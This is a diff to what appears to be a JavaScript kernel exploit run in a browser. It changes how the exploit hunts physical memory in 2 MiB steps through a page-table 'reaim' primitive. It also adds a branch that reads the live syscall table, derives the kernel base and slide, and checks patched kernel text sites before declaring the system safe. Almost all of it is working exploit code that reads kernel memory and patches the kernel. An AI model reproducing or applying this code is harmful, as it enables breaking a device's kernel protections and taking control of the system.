@@ -3339,46 +3339,52 @@
                 var KPRE = {"d1179403647":[0],"d3509882184":[1],"d2370306368":[2],"d139962":[3],"d1962902856":[4],"d2582118400":[5],"d1779797320":[6],"d1291815244":[7],"d2303262719":[8],"d2202604291":[9],"d3118997739":[10],"d251723776":[11],"d3850979413":[12,18,26,39,57,63,73,96],"d3054453019":[13],"d1977634107":[14],"d3277651968":[15],"d3054446656":[16],"d54589056":[17],"d3358887240":[19],"d4270410983":[20],"d3719954546":[21],"d1150944649":[22],"d2893525069":[23],"d822083609":[24],"d1208716104":[25],"d138448200":[27],"d814434304":[28],"d4130406400":[29],"d2303459328":[30],"d251984003":[31],"d2512054518":[32],"d166199408":[33],"d276113496":[34],"d1208541889":[35],"d1832226120":[36],"d1092580544":[37],"d280213760":[38],"d3343499357":[40],"d1291290956":[41],"d166262321":[42],"d3204476411":[43],"d3641019720":[44],"d4294967088":[45],"d2022033152":[46],"d3120562176":[47],"d4172746691":[48],"d3362342914":[49],"d2370371583":[50],"d2336751616":[51],"d3247000063":[52],"d88902977":[53],"d1090519041":[54],"d678986568":[55],"d3296937999":[56],"d3158439760":[58],"d2088600385":[59],"d4089825620":[60],"d2696446975":[61],"d10430":[62],"d3506429833":[64],"d1040187390":[65],"d1170223429":[66],"d1170813426":[67],"d3119051401":[68],"d3892314113":[69],"d813663041":[70],"d2315536008":[71],"d447":[72],"d55052482":[74],"d1912797827":[75],"d4270410944":[76],"d1207985768":[77],"d1581342017":[78],"d22722063":[79],"d7096":[80],"d148":[81],"d2425393362":[82],"d807683209":[83],"d3099034763":[84],"d1208912713":[85],"d3380954416":[86],"d648":[87],"d729137285":[88],"d2692814912":[89],"d265309499":[90],"d153980236":[91],"d3229941780":[92],"d5":[93],"d1259450":[94],"d3898":[95],"d33852692":[97],"d3704068":[98],"d549028710":[99],"d4203302134":[100],"d3938782443":[101],"d3224492681":[102],"d2534772040":[103],"d4035807596":[104],"d7352":[105],"d268433031":[106],"d1073789951":[107],"d3649652992":[108],"d11141119":[109],"d2302760564":[110],"d3237364223":[111],"d251773430":[112],"d959810376":[113],"d1290242380":[114],"d3345350656":[115],"d1963034952":[116],"d3924295680":[117],"d3893327103":[118],"d2302998409":[119],"d3905117534":[120],"d12564736":[121],"d1946288003":[122],"d4194495":[123],"d3224436828":[124],"d76366335":[125],"d2370180037":[126],"d1443797765":[127]};
                 var KX_KPB = 0, kHit = null, kProbed = 0, kT0 = Date.now();
                 (function(){
-                  // reaim's descriptor array spans a LIMITED index range
-                  // (fire BA measured "needs 387 slots, V's entry covers
-                  // 319"), so a round cannot straddle more than about
-                  // 20 MiB of physical space however few pages it maps.
-                  // Rounds are therefore 16 MiB wide = 256 descriptor
-                  // slots, holding the 8 grid points inside them.
-                  // The descriptor budget, derived rather than guessed:
-                  // N grid points at 2 MiB give N leaf descriptors, one
-                  // L1 descriptor per distinct kk (= N/2 here, because
-                  // 2 MiB of physical space is 32 descriptors and
-                  // kk = desc>>6), plus 2 L2 and 1-2 freeB bits. Fire BA
-                  // measured the ceiling as NORD = 319 and 256 points
-                  // needing 387, which matches 256 + 128 + 2 + 1 exactly.
-                  // 200 points cost 200 + 100 + 2 + 2 = 304 and reach
-                  // 400 MiB in ONE round -- and one round is what the
-                  // engine gives: fire BB got two and then the third
-                  // came back freeB 0.
-                  var STRIDE = 0x200000, NPR = 200;
-                  var SPAN = STRIDE * NPR, LIMIT = SPAN * 2;
-                  var kRounds = 0;
-                  for (var r0 = 0; r0 < LIMIT && !KX_KPB; r0 += SPAN) {
-                    if ((RA.cap_blocks - RA.cursor) < 60) {
-                      CK("KX0-HUNT-VA", "stopped at " + h32(r0)
-                         + ": VA budget down to "
-                         + (RA.cap_blocks - RA.cursor) + " blocks");
+                  // Batch size is derived from the live NORD descriptor budget
+                  // and remaining VA capacity. The old fixed 200-page batch
+                  // needs 305 descriptors, so it fails when NORD is smaller.
+                  // Count exactly the same L2/L1/leaf/freeB entries as reaim().
+                  var STRIDE = 0x200000, TOTAL_PROBES = 400, MAX_BATCH = 200;
+                  var kRounds = 0, kNext = 0;
+                  function huntDescNeed(firstPhys, count) {
+                    var LS = {}, L1 = {}, L2 = {};
+                    for (var h = 0; h < count; h++) {
+                      var dd = dOf(firstPhys + h * STRIDE) >>> 0;
+                      var kk = dd >>> 6, bb = dd & 63;
+                      LS[kk + ":" + bb] = 1;
+                      L1[(0x1000 + (kk >>> 6)) + ":" + (kk & 63)] = 1;
+                      L2[kk >>> 6] = 1;
+                    }
+                    var bits = 0, v = count;
+                    while (v) { bits += v & 1; v >>>= 1; }
+                    return Object.keys(LS).length + Object.keys(L1).length
+                         + Object.keys(L2).length + bits;
+                  }
+                  while (kNext < TOTAL_PROBES && !KX_KPB) {
+                    var remainVA = RA.cap_blocks - RA.cursor;
+                    var take = Math.min(MAX_BATCH, TOTAL_PROBES - kNext, remainVA);
+                    while (take > 0 && huntDescNeed(kNext * STRIDE, take) > NORD)
+                      take--;
+                    if (take < 1) {
+                      CK("KX0-HUNT-VA", "stopped at probe " + kNext
+                         + ": remaining VA " + remainVA + " blocks, NORD " + NORD
+                         + " cannot fit even one probe");
                       break;
                     }
-                    var ds = [], ps = [];
-                    for (var j = 0; j < NPR; j++) {
+                    var r0 = kNext * STRIDE, ds = [], ps = [];
+                    for (var j = 0; j < take; j++) {
                       var ph = r0 + j * STRIDE;
-                      if (ph >= LIMIT) break;
                       ps.push(ph); ds.push(dOf(ph));
                     }
-                    if (!ds.length) break;
                     kRounds++;
+                    var needSlots = huntDescNeed(r0, take);
+                    CK("KX0-HUNT-BATCH", "start " + h32(r0) + " pages " + take
+                       + " descriptors " + needSlots + "/" + NORD
+                       + " VA remaining " + remainVA);
                     var RH = reaim(ds, "khunt");
                     if (!RH.OK) {
                       CK("KX0-HUNT-ERR", "reaim failed at " + h32(r0)
                          + " after " + kProbed + " probes: " + RH.ERR);
-                      return;
+                      break;
                     }
                     for (var j2 = 0; j2 < ps.length && !KX_KPB; j2++) {
                       var bs2 = RH.va.add32(j2 * 0x10000);
@@ -3398,6 +3404,7 @@
                         break;
                       }
                     }
+                    kNext += take;
                   }
                 })();
                 CK("KX0-HUNT", kProbed + " pages probed on a 2 MiB grid "
@@ -3583,7 +3590,87 @@
                 RA.KXW = { rows: [], ok: false };
                 var SYSENT_RVAS = { "17837440": 1, "17837448": 1,
                                     "17837484": 1 };
-                if (!RA.KX.ok) {
+                if (RA.KX.alreadyPatchedAll) {
+                  // The text sites already contain the post-patch bytes.
+                  // Do not run the stock-only write path again. Verify the
+                  // live syscall table and every patch site before allowing
+                  // the next stage to proceed.
+                  RA.KX.step = "already-patched-verify";
+                  var SY_CALL = 0x1102d88, SY_NARG = 0x1102d80;
+                  var SY_THRCNT = 0x1102dac, KEXEC_RVA = 0x170a56;
+                  var spp2 = kxPhysOf(SY_CALL);
+                  var npp2 = kxPhysOf(SY_NARG);
+                  var tpp2 = kxPhysOf(SY_THRCNT);
+                  if (spp2 < 0 || npp2 < 0 || tpp2 < 0)
+                    throw "already-patched verify: sysent has no PDE";
+                  var SB2 = kxBase(spp2), NB2 = kxBase(npp2), TB2 = kxBase(tpp2);
+                  var sLo2 = p.read4(SB2.bs.add32(SB2.o)) >>> 0;
+                  var sHi2 = p.read4(SB2.bs.add32(SB2.o + 4)) >>> 0;
+                  if (sHi2 !== 0xffffffff)
+                    throw "already-patched verify: sy_call is not a kernel pointer";
+                  KX_TXT = (sLo2 - KEXEC_RVA) >>> 0;
+                  if ((KX_TXT & 0xfff) !== 0 || KX_TXT < 0x82200000)
+                    throw "already-patched verify: derived kernel base is invalid";
+                  var narg2 = p.read4(NB2.bs.add32(NB2.o)) >>> 0;
+                  var thrcnt2 = p.read4(TB2.bs.add32(TB2.o)) >>> 0;
+                  var expectedCall2 = (KX_TXT + KEXEC_RVA) >>> 0;
+                  var sysentOK2 = (sLo2 === expectedCall2 && narg2 === 2
+                                   && thrcnt2 === 1);
+                  RA.KXW.sysent_stock = null;
+                  RA.KXW.kbase_va = hx(0xffffffff, KX_TXT);
+                  RA.KXW.slide = h32((KX_TXT - 0x82200000) >>> 0);
+                  RA.KXW.sysent_is_nosys = false;
+                  RA.KXW.sy_call = { want: hx(0xffffffff, expectedCall2),
+                    got: hx(sHi2, sLo2), ok: (sHi2 === 0xffffffff && sLo2 === expectedCall2) };
+                  RA.KXW.rows.push({ label: "sy_narg", want: "0x2",
+                    got: h32(narg2), ok: narg2 === 2 });
+                  RA.KXW.rows.push({ label: "sy_thrcnt", want: "0x1",
+                    got: h32(thrcnt2), ok: thrcnt2 === 1 });
+
+                  // Force a cache-eviction pass, then independently re-read
+                  // all configured post-patch sites. This branch performs
+                  // no kernel writes.
+                  try {
+                    var KEV2 = alloc(8 * 1024 * 1024), kv82 = KEV2.u8;
+                    for (var kxE2 = 0; kxE2 < kv82.length; kxE2 += 64)
+                      kv82[kxE2] = 1;
+                    CK("KX-ALREADY-EVICT", "cache eviction pass completed");
+                  } catch (ke2) {
+                    CK("KX-ALREADY-EVICT", "cache eviction threw: " + ke2);
+                  }
+                  var avok2 = 0, avbad2 = 0, avtxt2 = [];
+                  RA.KXW.JLE = false;
+                  for (var av2 = 0; av2 < KX_SITES.length; av2++) {
+                    var arva2 = KX_SITES[av2][0], apost2 = KX_SITES[av2][2];
+                    if (apost2 === null) continue;
+                    var aph2 = kxPhysOf(arva2);
+                    if (aph2 < 0) { avbad2++; avtxt2.push(h32(arva2) + " no PDE"); continue; }
+                    var AB2 = kxBase(aph2);
+                    var ag2 = rdB(AB2.bs, AB2.o, apost2.length / 2);
+                    if (ag2 === apost2) avok2++;
+                    else { avbad2++; avtxt2.push(h32(arva2) + " got " + ag2); }
+                    if (arva2 === 4357616) RA.KXW.JLE = (ag2 === apost2);
+                  }
+                  RA.KXW.after_evict = { ok: avok2, bad: avbad2,
+                    sy_call: RA.KXW.sy_call.ok, detail: avtxt2 };
+                  RA.KXW.ok = (avbad2 === 0 && sysentOK2
+                               && RA.KXW.sy_call.ok && narg2 === 2
+                               && thrcnt2 === 1);
+                  CK("KX-ALREADY-VERIFY", "existing patch sites " + avok2
+                     + " verified, " + avbad2 + " failed; sysent "
+                     + RA.KXW.sy_call.got + ", narg=" + narg2
+                     + ", thrcnt=" + thrcnt2 + "; no writes performed");
+                  if (RA.KXW.ok && RA.KXW.JLE === true) {
+                    sr.VERDICT = "SAFE-TO-DIE"; sr.SAFE = true;
+                    sr.method = "verified-existing-jle-patch";
+                    try { window.__SR_SAFE = true; window.__SR = sr; }
+                    catch (eAlready) { }
+                    CK("SR-TEXT", "existing safe-release patch independently verified");
+                  } else {
+                    RA.KXW.ok = false;
+                    CK("KX-ALREADY-REFUSED", "existing kernel state did not pass every verification; safe release remains disabled");
+                  }
+                } else if (!RA.KX.ok) {
                   CK("KXW-REFUSED", "the stock check did not pass "
                      + "-- NOTHING was written");
                 } else {
